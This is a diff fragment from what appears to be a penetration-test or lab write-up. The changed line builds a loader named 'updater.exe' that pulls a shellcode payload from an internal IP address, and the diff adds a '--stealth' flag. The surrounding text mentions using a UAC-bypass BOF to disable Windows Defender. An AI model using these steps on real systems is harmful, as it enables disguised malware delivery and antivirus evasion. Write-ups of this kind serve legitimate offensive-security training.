@@ -363,7 +363,7 @@ Finished
 I can use `uacbypass` BOF to disable defender
 
 ```python
-❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe
+❯❯❯ python3 gen_loader.py -u http://10.200.154.169/http.x64.bin -t exe -o updater.exe --stealth
 ```
 
 Ill then generate another stager, this time an EXE
